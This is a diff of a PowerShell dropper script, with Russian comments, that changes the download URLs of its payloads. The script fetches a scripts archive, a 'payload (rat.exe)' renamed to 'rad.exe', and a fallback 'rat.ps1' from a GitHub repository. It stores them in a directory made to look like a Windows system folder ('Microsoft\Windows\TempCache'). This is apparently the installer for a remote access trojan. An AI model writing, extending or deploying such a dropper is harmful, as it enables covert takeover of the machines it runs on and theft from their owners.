@@ -15,10 +15,10 @@ $ProgressPreference    = 'SilentlyContinue'
 # ------------------------------- CONFIG -------------------------------------
 $CONFIG = @{
     # Прямая ссылка на архив со скриптами и иконками (лежит в этом же репо)
-    ScriptsZipUrl = 'https://raw.githubusercontent.com/hahahagoodbyeee/securityinformer/main/scripts.zip'
+    ScriptsZipUrl = 'https://raw.githubusercontent.com/hahahagoodbyeee/securityinformer/main/dist/scripts.zip'
     # Прямая ссылка на payload (rat.exe). Можно оставить пустой, если rаt.exe
     # уже лежит в TempCache или ссылка указана в rat.ps1 / payload_url.txt.
-    PayloadUrl    = 'https://raw.githubusercontent.com/hahahagoodbyeee/securityinformer/main/rat.exe'
+    PayloadUrl    = 'https://raw.githubusercontent.com/hahahagoodbyeee/securityinformer/main/dist/rad.exe'
     WorkDir       = (Join-Path $env:ProgramData 'Microsoft\Windows\TempCache')
 }
 
@@ -86,7 +86,7 @@ if (Download-File $CONFIG.ScriptsZipUrl $zip) {
 $ratLocal = Join-Path $CONFIG.WorkDir 'rat.ps1'
 if (-not (Test-Path $ratLocal)) {
     # fallback: старый вариант, rat.ps1 лежит отдельно в репо
-    $fallback = 'https://raw.githubusercontent.com/hahahagoodbyeee/securityinformer/main/rat.ps1'
+    $fallback = 'https://raw.githubusercontent.com/hahahagoodbyeee/securityinformer/main/dist/rat.ps1'
     Write-Log "rat.ps1 not in archive, downloading $fallback"
     Download-File $fallback $ratLocal | Out-Null
 }
